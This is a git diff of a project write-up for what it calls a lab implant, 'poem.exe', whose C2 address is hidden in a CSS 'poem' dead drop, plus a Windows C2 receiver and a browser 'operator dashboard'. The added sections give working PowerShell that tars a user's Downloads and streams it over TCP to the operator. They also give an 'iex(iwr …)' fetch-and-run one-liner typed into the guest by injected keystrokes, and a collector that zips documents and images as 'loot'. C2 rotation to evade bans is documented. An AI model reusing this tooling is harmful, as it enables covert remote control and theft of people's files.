@@ -37,7 +37,9 @@ Chronological summary of the work across this project.
 | 8 | Stood up a **C2 on the Windows host** (`c2_host.py`) and pulled a real image **out of the Kali VM** into the host's `received/`. | `c2-host/`; §6 |
 | 9 | Added `exfil-downloads.sh` (walk a folder, exfil every image) and the `pull-exfil.sh` helper; published the lab here. | `podamn@a7398ee`; this repo |
 | 10 | Built a **Windows `.exe`** of the implant (not just the Kali ELF) with PyInstaller and smoke-tested it on this host: `--resolve-only` → `92.119.165.74 fresh`; rotation `string→glass` → `92.119.165.201`. | `dist/poellm-implant-kali/dist/poem.exe` (10,138,068 B, §6.1) |
-| 11 | Tested the **Windows exfil channel** end-to-end on the host (real `tar` → 8-byte framing → `c2-host` receiver → unpack): 3 PNGs recovered, sha256 matched. Documented the NAT-VM procedure. | `out/lab-images/`; `c2-host/received/exfil-1796128284.tgz` (§6.2) |
+| 11 | Tested the **Windows exfil channel** end-to-end on the host (real `tar` → 8-byte framing → `c2-host` receiver → unpack): 3 PNGs recovered, sha256 matched. | `out/lab-images/`; `c2-host/received/exfil-1796128284.tgz` (§6.2) |
+| 12 | Exfiltrated the **real Windows 11 VM** (`win115`, NAT, no Guest Additions) and recovered its actual `Downloads` images — the payload tars the folder and ships it to the host's LAN IP `192.168.1.6:9999`; guest driven via `VBoxManage keyboardputscancode/keyboardputfile`, read back via `screenshotpng` + Windows OCR. | `out/lab-images-real/` (3 real images); `c2-host/received/exfil-1796131685.tgz` (20,323,503 B) (§6.2) |
+| 13 | Built a **single-file operator dashboard** (`dashboard.py`) that drives the whole dead-drop loop from a browser: edit/upload the poem and watch it resolve, **host-side ban** of the C2, **in-VM rotation test** (guest re-resolves and calls back the new IP), and a **zip collector** for docx/ppt/pdf/images from `win115`. | `c2-host/dashboard.py`; `c2-host/received/loot-*.zip` (§6.3) |
 
 **Repositories**
 
@@ -505,28 +507,123 @@ resolved IP can't be made to point at localhost (the poem dictionary has no
 with the receiver on `127.0.0.1` — the **framing + sha256 above are the genuine
 `exfil()` path**, only the destination address differs.
 
-**Doing it from the Windows 11 VM (NAT).** NAT can't reach the host's planted
-address, so keep it self-contained inside the VM:
+**Grabbing the real images out of the Windows 11 VM (win115, NAT).**
+Verified end-to-end on 2026-12-01: the VM's `Downloads` folder was tarred and
+shipped to the host; **3 genuine image files** were recovered.
+
+Environment / constraints for this VM:
+
+- Guest OS Windows 11, user `vboxuser`; `nic1="nat"` (default NAT, gateway `10.0.2.2`).
+- **No Guest Additions** (`GuestAdditionsRunLevel=0`) → `VBoxManage guestcontrol
+  copyto/copyfrom` and VirtualBox **shared folders are unavailable**.
+- The guest drives only through **virtual-keyboard injection** and is read back
+  through **screenshots** (see below).
+
+Key finding — **`10.0.2.2` does not reach the host's TCP listeners** here. With
+the host firewall *fully disabled* the guest's SYN to `10.0.2.2:9999` still
+never arrived, so it is not a firewall drop: this VBox NAT build does not
+host-forward the alias to loopback. The path that **does** work is the host's
+**LAN address** (`192.168.1.6`) — the guest reaches it through the NAT uplink.
+
+Procedure:
 
 ```powershell
-# 1. In the VM, ELEVATED: give the VM the C2 address on loopback
-netsh interface ipv4 add address "Loopback Pseudo-Interface 1" 92.119.165.74 255.255.255.255
+# 0. Host: serve the payload and run the receiver (ports 8081 + 9999)
+cd $env:TEMP\labserve
+python -m http.server 8081                 # one terminal
+python c2-host\c2_host.py                  # another terminal
 
-# 2. In the VM: run the receiver (needs Python), then exfil a folder
-python c2_host.py
-$env:SUPPORT_URL = "https://raw.githubusercontent.com/jestermoon01/poem/main/lab/dropbox/www/ejejejdfbbebe/nodejs.org/refs/heads/main/static/dash.css"
-.\poem.exe --exfil "$env:USERPROFILE\Downloads\lab-images"
+# 1. Payload x.txt (served as text/plain so .Content is a string) — runs in the guest:
+#    tar the guest's Downloads, then 8-byte big-endian length + tar.gz to the host
+$d  = Join-Path $env:USERPROFILE 'Downloads'
+$t  = Join-Path $env:TEMP 'exfil.tgz'
+tar.exe -czf $t -C $d .
+$b  = [IO.File]::ReadAllBytes($t)
+$n  = [BitConverter]::GetBytes([int64]$b.Length); [Array]::Reverse($n)
+$c  = New-Object Net.Sockets.TcpClient('192.168.1.6', 9999)
+$s  = $c.GetStream(); $s.Write($n,0,8); $s.Write($b,0,$b.Length); $s.Flush(); $c.Close()
 
-# 3. Verify in the VM
-tar xzf .\received\exfil-<ts>.tgz -C .\unpacked
+# 2. Drive the guest (no Guest Additions). Win+R = scancode e0 5b 13 e0 db 93, Enter = 1c 9c.
+#    keyboardputfile types a file's contents as keystrokes (avoids SendKeys quoting issues).
+$vb = "C:\Program Files\Oracle\VirtualBox\VBoxManage.exe"
+& $vb controlvm win115 keyboardputscancode e0 5b 13 e0 db 93   # open Run dialog
+& $vb controlvm win115 keyboardputfile  .\runcmd.txt            # e.g. powershell -noexit -Command "iex((iwr http://192.168.1.6:8081/x.txt -UseBasicParsing).Content)"
+& $vb controlvm win115 keyboardputscancode 1c 9c                # Enter
+
+# 3. "See" the guest without a multimodal model:
+& $vb controlvm win115 screenshotpng shot.png                  # then read text via Windows.Media.Ocr
+
+# 4. Host: receive + unpack
+#    c2.log:  [exfil] 192.168.1.6 -> exfil-1796131685.tgz (20323503 bytes)
+tar.exe -xzf "c2-host\received\exfil-1796131685.tgz" -C out\exfil-vm-20261201
 ```
 
-`--exfil` tars the **whole folder**, so point it at a folder that holds only what
-you want to move (the Kali [`exfil-downloads.sh`](file:///c:/Users/PC/Pictures/Poellm%20lab/poellm-lab/dist/poellm-implant-kali/exfil-downloads.sh) filtered by image
-extension; the Windows path takes a folder).
+Recovered (in [`out/lab-images-real/`](file:///c:/Users/PC/Pictures/Poellm%20lab/poellm-lab/out/lab-images-real)) — signatures checked, all real:
 
+| file | bytes | type |
+|---|---|---|
+| `naruto.avif` | 283,303 | AVIF (`ftyp avif`) |
+| `naruto-series.avif` | 114,185 | AVIF (`ftyp avif`) |
+| `OSK.jpg` | 39,970 | JPEG (`JFIF`) |
 
+Two gotchas to remember:
 
+- Serve the payload as **`.txt`** (`text/plain`). Python's `http.server` returns
+  `.ps1` as `application/octet-stream`, so `(iwr …).Content` is a `byte[]` and
+  `iex` fails with *"Cannot convert 'System.Byte[]' to the type 'System.String'"*.
+- `--exfil` / the folder tar moves the **whole folder**, so point it at a folder
+  holding only what you want to move.
+
+---
+
+### 6.3 Operator dashboard (`c2-host/dashboard.py`)
+
+A single-file, **stdlib-only** control plane that wraps the whole loop (dead drop,
+C2, and the `win115` VM) behind one browser page. It serves the dead-drop tree
+*itself*, so the guest resolves the poem against **this** dashboard:
+
+```
+http://192.168.1.6:8890/ejejejdfbbebe/nodejs.org/refs/heads/main/static/dash.css
+```
+
+Start it (binds `8890` HTTP, `3778` beacon, `9999` exfil):
+
+```powershell
+python c2-host\dashboard.py
+# open http://127.0.0.1:8890/
+```
+
+It loads the **real resolver** (`dist/poellm-implant-kali/resolver.py`) by path,
+so the four anchors, the `word→byte` dictionary and the `ORDER = (3,4,1,2)` byte
+order are the shipped ones — never re-implemented. Editing a word re-runs the
+same extraction rules the implant uses.
+
+Five things it does, all verified in this run:
+
+| capability | how it works | evidence |
+| --- | --- | --- |
+| **Poem: edit / upload** | `POST /api/poem` with the full text, or `{anchor,word}` to swap one word; validates by re-resolving before it writes `dash.css` (+ mirror). The `Upload` button reads a local `.css`/`.txt` into the textarea. | `92.119.165.74` → anchor 4 `diode→wire` → **`92.88.201.74`** |
+| **Set the C2 by IP** | `POST /api/setip {ip}` reverse-maps each octet to its anchor word (`BYTE_WORD`) and rewrites all four anchors, then re-resolves to confirm. Refuses octets that aren't in the dictionary and lists the usable set. | `92.119.165.74` → anchors 3=`driver` 4=`diode` 1=`decryption` 2=`string`; `92.119.165.5` **rejected** (no word for `5`) |
+| **Host-side ban** | `POST /api/ban {on:true}` sets a flag; the `Beacon`/`Exfil` TCP handlers drop in-flight traffic and log it. The VM is untouched — the implant just "loses" its C2. | `[exfil] BLOCKED by host-side ban from 192.168.1.6`; no file written, then a second collect after `{on:false}` landed `loot-1796133470.zip` |
+| **Rotation test in win115** | `POST /api/rotate` injects a `poem.exe --resolve-only` one-liner via Win+R, and the guest **calls back** `GET /api/guest_resolve?ip=<ip>` — no OCR parsing needed (OCR still mangles to `92.119.201.7L1`). | guest callback **`92.88.201.74` == expected** after the rotation |
+| **Collect → zip** | `POST /api/collect` with a file-type list; the injected PS walks `Desktop/Documents/Downloads/Pictures/Videos`, `Compress-Archive`s the matches, and ships the zip with the 8-byte framing to `:9999`. | `loot-1796133339.zip` (14.5 MB) = 3 `.docx` + 2 `.avif` + 1 `.jpg` |
+
+The dashboard renders the resolved C2, the per-anchor word→byte table, the live
+C2 log, and a **Received files** list (name, size, **date**, download link via
+`/files/<name>`).
+
+Guest plumbing is the same trick as §6.2 (no Guest Additions): drive with
+`VBoxManage controlvm keyboardputscancode` (Win+R = `e0 5b 13 e0 db 93`,
+Enter = `1c 9c`) and `keyboardputfile`; read back with `screenshotpng` + Windows
+OCR. Two carry-overs that matter:
+
+- Serve injected payloads as **`.txt`** (`text/plain`) so `(iwr …).Content` is a
+  string for `iex`.
+- The guest reaches the host at its **LAN IP `192.168.1.6`** — `10.0.2.2` does
+  not forward to host listeners in this VBox NAT build.
+
+API surface: `GET /api/state`, `/api/log`, `/api/guest_resolve`, `/payload/<n>`,
+`/files/<n>`; `POST /api/poem`, `/api/ban`, `/api/rotate`, `/api/collect`.
 
 ---
 
@@ -576,7 +673,9 @@ docker compose exec -T operator python rotate.py --word glass          # rotate
 | `poellm-lab/dist/poellm-implant-kali/persist.sh` | systemd `Restart=always` unit install |
 | `poellm-lab/dist/poellm-implant-kali/pull-exfil.sh` | unpack/serve the C2's `exfil-*.tgz` out of Kali |
 | `poellm-lab/dist/poellm-implant-kali/exfil-downloads.sh` | find every image in a folder (`~/Downloads` default) and exfiltrate them |
-| `c2-host/c2_host.py` | host-side C2 (beacon/shell/update/exfil + HTTP 81 + browse 8080) |
-| `c2-host/setup-address.ps1` / `.cmd` | plant `92.119.165.74/32` on the host + open the firewall (elevated) |
+| `poellm-lab/c2-host/c2_host.py` | host-side C2 (beacon/shell/update/exfil + HTTP 81 + browse 8080) |
+| `poellm-lab/c2-host/dashboard.py` | one-file operator dashboard: poem edit/upload, host-side C2 ban, in-VM rotation test, docx/ppt/pdf/image zip collector (§6.3) |
+| `poellm-lab/c2-host/received/` | runtime dir (git-ignored): `exfil-*.tgz` and collector `loot-*.zip` shipped from `win115` |
+| `poellm-lab/c2-host/setup-address.ps1` / `.cmd` | plant `92.119.165.74/32` on the host + open the firewall (elevated) |
 | `poellm-lab/dist/poellm-implant-kali.tar.gz` | Kali executable package |
 | `poellm-lab/dist/poellm-implant-kali/dist/poem.exe` | Windows single-file executable (PyInstaller onefile; renamed from `libgcrypt.exe`) |
